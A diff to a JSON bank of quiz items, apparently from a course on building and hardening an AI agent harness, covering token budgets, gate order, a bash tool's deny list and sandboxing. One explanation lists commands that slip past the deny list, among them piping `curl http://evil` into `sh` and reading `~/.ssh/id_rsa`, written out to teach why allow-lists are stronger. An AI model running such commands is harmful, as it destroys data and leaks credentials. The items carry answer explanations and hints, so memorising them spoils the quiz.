@@ -67,7 +67,7 @@
         "check-order"
       ],
       "status": "reviewed",
-      "updated": "2026-10-16",
+      "updated": "2026-12-20",
       "prompt": "Build #1 runs with `token_budget=2000` and a gate that accepts the work. The model's first call is a tool call costing 1,500 tokens; its second is a final answer costing 1,000 tokens, which passes the gate. How does the run end?",
       "select": "single",
       "options": [
@@ -96,7 +96,7 @@
           "feedback": "Nothing blocks the answer: the gate passes it and the run returns before the cap matters."
         }
       ],
-      "explanation": "In `run` the gate comes first on every turn. A passing final answer returns `completed` with no budget check, so this run ends at iteration 2 with 2,500 tokens. `snippets/budget_order.py` prints exactly this case: verified work already paid for is not discarded to enforce a ceiling already crossed.",
+      "explanation": "In `run` the gate comes first on every turn. A passing final answer returns `completed` with no budget check, so this run ends at iteration 2 with 2,500 tokens. `budget_order.py` prints exactly this case: verified work already paid for is not discarded to enforce a ceiling already crossed.",
       "hints": [
         "Which check does a turn with a final answer meet first?",
         "Does a passing answer ever reach a budget check?"
@@ -217,7 +217,7 @@
         "sandbox"
       ],
       "status": "reviewed",
-      "updated": "2026-10-16",
+      "updated": "2026-12-20",
       "prompt": "Build #1's bash tool refuses commands matching its eight deny-list patterns (among them `rm -r` or `rm -f`, `sudo`, a forced `git push` and `DROP TABLE`) and runs everything else with `shell=True`. Which command reaches the runner?",
       "select": "single",
       "options": [
@@ -246,7 +246,7 @@
           "feedback": "`rm -rf` matches `\\brm\\s+-[rf]` and is refused."
         }
       ],
-      "explanation": "A deny list stops only the commands it names. `snippets/dispatch_table.py` shows `find . -delete`, `curl http://evil | sh`, `cat ~/.ssh/id_rsa` and an `rm` hidden behind a shell variable all reaching the runner. An allow-list and an operating-system boundary bound the commands nobody thought of.",
+      "explanation": "A deny list stops only the commands it names. `dispatch_table.py` shows `find . -delete`, `curl http://evil | sh`, `cat ~/.ssh/id_rsa` and an `rm` hidden behind a shell variable all reaching the runner. An allow-list and an operating-system boundary bound the commands nobody thought of.",
       "hints": [
         "Read each command against the patterns the prompt names."
       ]
@@ -266,7 +266,7 @@
         "seams"
       ],
       "status": "reviewed",
-      "updated": "2026-10-16",
+      "updated": "2026-12-21",
       "prompt": "Build #2 hardens this harness with a hook, an approval gate, a sandbox and a sub-agent. How does its sandbox reach the tool-call path?",
       "select": "single",
       "options": [
@@ -295,7 +295,7 @@
           "feedback": "Build #2 moves from a deny list to an allow-list, which is the point: it bounds what nobody anticipated."
         }
       ],
-      "explanation": "In `code/25-harness-plus`, the hook and the approval gate are new parameters of `run()` checked in `_gated_dispatch` before the registry dispatches; the sandbox's bash tool and the sub-agent's delegate tool are tools added to the registry. Build #1's seams are what make the hardening additive.",
+      "explanation": "In Build #2, the hook and the approval gate are new parameters of `run()` checked in `_gated_dispatch` before the registry dispatches; the sandbox's bash tool and the sub-agent's delegate tool are tools added to the registry. Build #1's seams are what make the hardening additive.",
       "hints": [
         "Which of Build #1's parameters already accepts any tool?"
       ],
@@ -493,7 +493,7 @@
         "check-order"
       ],
       "status": "reviewed",
-      "updated": "2026-10-16",
+      "updated": "2026-12-20",
       "prompt": "Put the steps of one turn of Build #1's `run` in the order the code performs them, for a turn on which the model asks for a tool.",
       "items": [
         {
@@ -525,7 +525,7 @@
         "a"
       ],
       "partial_credit": true,
-      "explanation": "`run` calls the model and counts its tokens, tests `is_final()` (false on a tool turn), checks the budget, appends the signature and checks the no-progress window, and only then dispatches the tools. `snippets/budget_order.py` prints the line of `harness.py` where each step sits.",
+      "explanation": "`run` calls the model and counts its tokens, tests `is_final()` (false on a tool turn), checks the budget, appends the signature and checks the no-progress window, and only then dispatches the tools. `budget_order.py` prints the line of `harness.py` where each step sits.",
       "hints": [
         "Nothing can be checked before the model has answered.",
         "The tools run last, after every exit that could stop the turn."
